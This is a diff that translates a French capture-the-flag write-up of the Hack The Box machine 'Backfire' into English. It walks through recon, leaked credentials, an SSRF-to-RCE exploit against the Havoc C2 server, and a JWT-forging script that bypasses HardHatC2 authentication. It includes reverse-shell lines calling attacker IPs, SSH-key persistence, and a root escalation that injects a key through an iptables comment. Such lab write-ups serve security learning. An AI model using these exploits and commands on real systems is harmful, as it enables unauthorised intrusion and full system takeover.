@@ -39,21 +39,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (2802).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2803).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.49 -oN allPorts
@@ -61,9 +61,9 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.49 -oN allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2804).png" alt=""><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap: (22,443,8000)
+Port version scan with Nmap: (22,443,8000)
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,443,8000 10.10.11.49 -oN targeted
@@ -73,14 +73,14 @@ nmap -sCV -p22,443,8000 10.10.11.49 -oN targeted
 
 ### Port 8000
 
-Sur le port 8000, nous trouvons deux fichiers intéressants :
+On port 8000, we find two interesting files:
 
 * `disable_tls.path`
 * `havoc.yaotl`
 
 <figure><img src="../../../.gitbook/assets/image (2806).png" alt=""><figcaption></figcaption></figure>
 
-Le fichier **havoc.yaotl** contient deux utilisateurs avec leurs mots de passe ainsi qu'un nom de domaine :
+The **havoc.yaotl** file contains two users with their passwords and a domain name:
 
 * **ilya:** `CobaltStr1keSuckz!`
 * **sergej:** `1w4nt2sw1tch2h4rdh4tc2`
@@ -88,11 +88,11 @@ Le fichier **havoc.yaotl** contient deux utilisateurs avec leurs mots de passe a
 
 <figure><img src="../../../.gitbook/assets/image (2807).png" alt=""><figcaption></figcaption></figure>
 
-Nous ajoutons ce nom d'hôte dans notre fichier `/etc/hosts` pour faciliter l'accès.
+We add this hostname in our `/etc/hosts` file for easier access.
 
 <figure><img src="../../../.gitbook/assets/image (2808).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Le fichier **disable\_tls.path** contient un patch pour désactiver TLS sur le port de gestion WebSocket (40056) dans Havoc. Ce patch remplace "wss://" par "ws://" et retire la configuration SSL pour le client et le serveur. L'auteur justifie ce changement en précisant que ce port n'accepte que les connexions locales via SSH forwarding, réduisant ainsi les risques de sécurité. Ce patch semble également être une ironie sur le manque de travail de l'utilisateur **sergej**.
+The **disable\_tls.path** file contains a patch to disable TLS on the WebSocket management port (40056) in Havoc. This patch replaces "wss://" with "ws://" and removes the SSL configuration for both client and server. The author justifies this change by specifying that this port only accepts local connections via SSH forwarding, thus reducing security risks. This patch also seems to be an irony on user **sergej**'s lack of work.
 
 <figure><img src="../../../.gitbook/assets/image (2809).png" alt=""><figcaption></figcaption></figure>
 
@@ -100,7 +100,7 @@ Le fichier **disable\_tls.path** contient un patch pour désactiver TLS sur le p
 
 {% embed url="https://github.com/thisisveryfunny/CVE-2024-41570-Havoc-C2-RCE" %}
 
-Pour exploiter la vulnérabilité SSRF dans Havoc, nous créons un fichier `payload.sh` contenant le code suivant :
+To exploit the SSRF vulnerability in Havoc, we create a `payload.sh` file containing the following code:
 
 ```bash
 #!/bin/bash
@@ -108,19 +108,19 @@ Pour exploiter la vulnérabilité SSRF dans Havoc, nous créons un fichier `payl
 bash -i >& /dev/tcp/10.10.14.254/4444 0>&1
 ```
 
-Ensuite, nous mettons en place un serveur web pour héberger notre payload avec la commande suivante :
+Next, we set up a web server to host our payload with the following command:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Nous écoutons ensuite sur le port 4444 avec netcat pour recevoir la connexion inversée :
+We then listen on port 4444 with netcat to receive the reverse connection:
 
 ```bash
 nc -nlvp 4444
 ```
 
-Nous modifions le script pour y inclure les informations pertinentes, puis exécutons l'exploitation via la commande suivante :
+We modify the script to include the relevant information, then run the exploit via the following command:
 
 <figure><img src="../../../.gitbook/assets/image (2811).png" alt=""><figcaption></figcaption></figure>
 
@@ -128,9 +128,9 @@ Nous modifions le script pour y inclure les informations pertinentes, puis exéc
 python3 exploit.py -t https://backfire.htb -i 127.0.0.1 -p 40056
 ```
 
-**Accès utilisateur :**
+**User access:**
 
-L'utilisateur **ilya** permet de se connecter à la machine cible.
+The user **ilya** allows you to connect to the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2810).png" alt=""><figcaption></figcaption></figure>
 
@@ -150,11 +150,11 @@ export TERM=xterm
 
 <figure><img src="../../../.gitbook/assets/{AE475101-4396-469A-BA85-F8A3B0B55636}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Nous observons qu'une tâche cron expulse notre session toutes les 2 minutes. Pour contourner ce problème, nous allons créer des clés SSH.
+We observe that a cron job evicts our session every 2 minutes. To work around this problem, we will create SSH keys.
 
-### **Création de clés SSH :**
+### **Creating SSH keys:**
 
-Nous générons une nouvelle clé SSH en utilisant la commande suivante :
+We generate a new SSH key using the following command:
 
 {% code overflow="wrap" %}
 ```bash
@@ -164,7 +164,7 @@ ssh-keygen -t rsa -b 4096 -f ~/.ssh/id_rsa
 
 <figure><img src="../../../.gitbook/assets/{AA9D8671-4A32-4556-A9F3-3289AB78EC50}.png" alt=""><figcaption></figcaption></figure>
 
-Nous modifions ensuite le fichier `authorized_keys` pour y ajouter notre clé publique :
+We then modify the `authorized_keys` file to add our public key:
 
 {% code overflow="wrap" %}
 ```bash
@@ -174,7 +174,7 @@ echo "YOU KEY" | tee -a ~/.ssh/authorized_keys
 
 <figure><img src="../../../.gitbook/assets/image (761).png" alt=""><figcaption></figcaption></figure>
 
-Nous nous connectons ensuite à la machine cible en utilisant SSH :
+We then connect to the target machine using SSH:
 
 ```bash
 ssh ilya@backfire.htb
@@ -184,25 +184,25 @@ ssh ilya@backfire.htb
 
 ### **Pivoting utilisateur Sergej :**
 
-Dans le répertoire de l'utilisateur `ilya`, nous trouvons un fichier `hardhat.txt` contenant le message suivant :
+In the directory of user `ilya`, we find a file `hardhat.txt` containing the following message:
 
-> Sergej a dit qu'il avait installé HardHatC2 pour effectuer des tests et n'avait pas modifié les paramètres par défaut. J'espère qu'il préfère Havoc car je ne veux pas apprendre un autre framework C2, et Go
+> Sergej said he installed HardHatC2 for testing and didn't change the default settings. I hope he prefers Havoc because I don't want to learn another framework C2, and Go
 
 <figure><img src="../../../.gitbook/assets/image (763).png" alt=""><figcaption></figcaption></figure>
 
-Nous examinons les ports internes avec la commande `netstat` :
+We examine the internal ports with the `netstat` command:
 
 ```bash
 netstat -tuln
 ```
 
-Les ports 5000 et 7096 semblent particulièrement intéressants.
+Ports 5000 and 7096 seem particularly interesting.
 
 <figure><img src="../../../.gitbook/assets/image (764).png" alt=""><figcaption></figcaption></figure>
 
 **Port forwarding :**
 
-Nous effectuons un port forwarding avec SSH pour accéder aux services internes :
+We perform port forwarding with SSH to access internal services:
 
 ```bash
 ssh -L 5000:127.0.0.1:5000 -L 7096:127.0.0.1:7096 ilya@backfire.htb
@@ -210,7 +210,7 @@ ssh -L 5000:127.0.0.1:5000 -L 7096:127.0.0.1:7096 ilya@backfire.htb
 
 ## **Port 7096 - HardHatC2 CMS :**
 
-Sur le port 7096, nous trouvons le CMS HardHat.
+On port 7096 we find the HardHat CMS.
 
 <figure><img src="../../../.gitbook/assets/{CAF9B213-D2BF-438F-920E-62388C3679DA}.png" alt=""><figcaption></figcaption></figure>
 
@@ -218,7 +218,7 @@ Sur le port 7096, nous trouvons le CMS HardHat.
 
 {% embed url="https://blog.sth.sh/hardhatc2-0-days-rce-authn-bypass-96ba683d9dd7" %}
 
-Nous utilisons le script suivant pour contourner l'authentification et créer un nouvel utilisateur :
+We use the following script to bypass authentication and create a new user:
 
 ```python
 import jwt  
@@ -264,7 +264,7 @@ r = requests.post(burp0_url, headers=burp0_headers, json=burp0_json, verify=Fals
 print(r.text)
 ```
 
-Le script génère l'utilisateur `jordan` avec le rôle `TeamLead`.
+The script generates user `jordan` with role `TeamLead`.
 
 <figure><img src="../../../.gitbook/assets/image (766).png" alt=""><figcaption></figcaption></figure>
 
@@ -272,23 +272,23 @@ Le script génère l'utilisateur `jordan` avec le rôle `TeamLead`.
 
 ### Hardhat C2 (RCE)
 
-Sur la partie `ImplantInteract`, nous avons accès à un terminal. En exécutant la commande `whoami`, nous voyons que nous sommes connectés en tant qu'utilisateur `sergej`.
+On the `ImplantInteract` part, we have access to a terminal. Running the `whoami` command, we see that we are logged in as user `sergej`.
 
 <figure><img src="../../../.gitbook/assets/image (767).png" alt=""><figcaption></figcaption></figure>
 
-Nous établissons une reverse shell pour l'utilisateur `sergej` en écoutant sur le port 443 :
+We establish a reverse shell for user `sergej` by listening on port 443:
 
 ```bash
 nc -nlvp 443
 ```
 
-Et exécutons la commande suivante pour établir la connexion inversée
+And let's run the following command to make the reverse connection
 
 ```bash
 bash -c "bash -i >& /dev/tcp/10.10.14.163/443 0>&1"
 ```
 
-Une fois connecté, nous ajoutons notre clé SSH à `authorized_keys` pour pouvoir nous reconnecter Easyment :
+Once connected, we add our SSH key to `authorized_keys` to be able to easily reconnect:
 
 <figure><img src="../../../.gitbook/assets/{5CF0CBAF-AF14-482B-B5CD-78B0329A1283}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -300,9 +300,9 @@ echo "your key" | tee -a ~/.ssh/authorized_keys
 
 ### **Sudo - IP-Tables**
 
-**Vérification des droits sudo**
+**Checking sudo rights**
 
-Nous commençons par vérifier les droits sudo disponibles sur la machine :
+We start by checking the sudo rights available on the machine:
 
 ```bash
 sudo -l
@@ -310,20 +310,20 @@ sudo -l
 
 <figure><img src="../../../.gitbook/assets/{17667C7C-F156-4A91-BD54-F52F5758E629}.png" alt="" width="556"><figcaption></figcaption></figure>
 
-Nous découvrons que l'utilisateur dispose des droits `sudo` sans mot de passe pour les commandes suivantes :
+We discover that the user has `sudo` rights without password for the following commands:
 
 * `/usr/sbin/iptables`
 * `/usr/sbin/iptables-save`
 
-**Génération d’une paire de clés SSH**
+**Generating an SSH key pair**
 
-Nous générons une paire de clés SSH pour injecter notre clé publique dans les fichiers d'authentification de root :
+We generate an SSH key pair to inject our public key into root's authentication files:
 
 ```bash
 ssh-keygen  -t ed25519
 ```
 
-Voici la clé publique générée :
+Here is the generated public key:
 
 {% code overflow="wrap" %}
 ```
@@ -331,9 +331,9 @@ ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAcikYtchlCaD+kDGQOFivZDZ27BZ4QodyiLhBAkTgNl
 ```
 {% endcode %}
 
-**Injection de la clé publique dans iptables**
+**Public key injection into iptables**
 
-Nous utilisons le champ `--comment` d’`iptables` pour injecter notre clé publique dans une règle
+We use the `--comment` field of `iptables` to inject our public key into a rule
 
 {% code overflow="wrap" %}
 ```bash
@@ -341,7 +341,7 @@ sudo /usr/sbin/iptables -A INPUT -i lo -j ACCEPT -m comment --comment $'\nssh-ed
 ```
 {% endcode %}
 
-Nous vérifions que la règle a bien été ajoutée :
+We check that the rule has been added:
 
 ```bash
  sudo /usr/sbin/iptables -L
@@ -349,17 +349,17 @@ Nous vérifions que la règle a bien été ajoutée :
 
 <figure><img src="../../../.gitbook/assets/image (439).png" alt=""><figcaption></figcaption></figure>
 
-**Sauvegarde dans le fichier authorized\_keys**
+**Save in authorized\_keys file**
 
-Nous sauvegardons les règles iptables dans un fichier qui sera utilisé comme fichier `authorized_keys` de l'utilisateur root :
+We save the iptables rules in a file which will be used as the root user's `authorized_keys` file:
 
 ```bash
 sudo /usr/sbin/iptables-save -f /root/.ssh/authorized_keys2
 ```
 
-**Connexion en tant que root**
+**Login as root**
 
-Enfin, nous pouvons nous connecter en SSH en tant que root :
+Finally, we can connect via SSH as root:
 
 ```bash
 ssh root@backfire.htb
